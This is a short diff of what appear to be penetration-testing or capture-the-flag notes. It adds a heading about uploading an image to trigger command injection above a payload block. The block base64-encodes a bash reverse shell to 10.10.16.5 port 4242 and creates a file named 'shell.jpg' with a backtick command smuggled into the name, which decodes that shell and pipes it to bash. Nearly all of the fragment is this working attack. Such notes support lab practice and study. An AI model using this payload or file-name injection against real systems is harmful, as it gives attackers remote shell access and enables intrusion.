@@ -12,6 +12,7 @@
 `strings`
 
 # Payload
+### upload image to trigger command injection
 ```
 echo -n "bash -c 'bash -i >& /dev/tcp/10.10.16.5/4242 0>&1'" | base64
 touch 'shell.jpg; `echo YmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi41LzQyNDIgMD4mMSc= | base64 -d | bash `;'
